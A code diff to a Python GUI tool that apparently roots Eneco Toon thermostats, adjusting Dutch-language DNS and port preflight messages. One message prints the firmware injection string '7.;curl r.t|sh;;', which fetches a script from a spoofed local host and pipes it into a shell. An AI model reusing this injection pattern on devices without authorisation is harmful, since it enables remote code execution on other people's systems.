@@ -735,8 +735,9 @@ class ToonRootGUI:
         self.use_1_1_inject_var = tk.BooleanVar(value=False)
         ttk.Checkbutton(
             ip_frame,
-            text="Gebruik klassieke '1.1' (1.0.0.1) injectie i.p.v. DNS 'r.t' (beide 16 tekens; 1.1 vereist hotspot/static route naar laptop)",
+            text="Alleen voor hotspot/static-route: gebruik '1.1' (1.0.0.1) i.p.v. DNS 'r.t' (beide 16 tekens; laat uit bij gewone router/Opal)",
             variable=self.use_1_1_inject_var,
+            command=lambda: self._run_preflight_checks(user_initiated=True),
             style="Card.TCheckbutton",
         ).grid(row=2, column=0, columnspan=7, sticky="w", padx=4, pady=(2, 0))
 
@@ -2628,20 +2629,48 @@ class ToonRootGUI:
                 )
             self.btn_sync_vlan_dns.configure(state="normal" if (can_sync_vlan_dns and self._unifi_verified) else "disabled")
 
-        # 4. Upstream DNS
-        if not is_valid_ipv4(upstream_dns):
+        # 4. Upstream DNS & korte hostmodus
+        if not upstream_dns:
+            has_warn = True
+            entries.append(
+                (
+                    "warn",
+                    "[LET OP] Upstream DNS is leeg — bij starten wordt automatisch 1.1.1.1 gebruikt (werkt ook volledig offline zonder WAN).\n",
+                )
+            )
+        elif not is_valid_ipv4(upstream_dns):
             has_error = True
-            entries.append(("err", f"[FOUT] Ongeldig Upstream DNS IPv4-adres: '{upstream_dns}'.\n"))
+            entries.append(
+                (
+                    "err",
+                    f"[FOUT] Ongeldig Upstream DNS IPv4-adres: '{upstream_dns}'. Tip: laat dit gewoon op 1.1.1.1 staan (werkt ook offline).\n",
+                )
+            )
         elif is_self_loop_upstream("0.0.0.0", upstream_dns, selected_ip):
             has_error = True
             entries.append(
                 (
                     "err",
-                    f"[FOUT] Upstream DNS ({upstream_dns}) mag niet verwijzen naar 127.0.0.1 of je Laptop-IP (veroorzaakt DNS-lus).\n",
+                    f"[FOUT] Upstream DNS ({upstream_dns}) mag niet verwijzen naar 127.0.0.1 of je Laptop-IP (veroorzaakt DNS-lus). Tip: laat op 1.1.1.1 staan.\n",
                 )
             )
         else:
-            entries.append(("ok", f"[OK] Upstream DNS-server: {upstream_dns}\n"))
+            entries.append(
+                (
+                    "ok",
+                    f"[OK] Upstream DNS-server: {upstream_dns} (alleen voor internetdomeinen; laat op 1.1.1.1 — werkt ook offline zonder WAN)\n",
+                )
+            )
+
+        if self.use_1_1_inject_var.get():
+            has_warn = True
+            entries.append(
+                (
+                    "warn",
+                    "[LET OP] '1.1' (1.0.0.1) staat aangevinkt: werkt NIET achter een gewone router/UniFi/GL.iNet Opal zonder static route naar je laptop. "
+                    "Vink uit voor veilig gebruik via lokale DNS 'r.t'.\n",
+                )
+            )
 
         # 5. Poorten
         if self.dns_server and self.dns_server.is_running:
@@ -2726,8 +2755,9 @@ class ToonRootGUI:
         entries.append(
             (
                 "info",
-                "\nOpmerking poorten: Toon-firmware vereist vast UDP/53 en TCP/31080. "
-                "De Payload-poort staat standaard op 80 (kortste Toon-injectie zonder ':poort', automatisch fallback naar 31080 indien bezet).",
+                "\nOpmerking: Toon-firmware vereist vast UDP/53 en TCP/31080; Payload-poort 80 geeft de vereiste 16-teken string (7.;curl r.t|sh;;). "
+                "Upstream DNS (1.1.1.1) mag altijd blijven staan en de hele tool werkt ook volledig offline zonder internet/WAN "
+                "(FreeToon/ReToon gebruiken Windows-internet of de meegeleverde offline bestanden).",
             )
         )
 
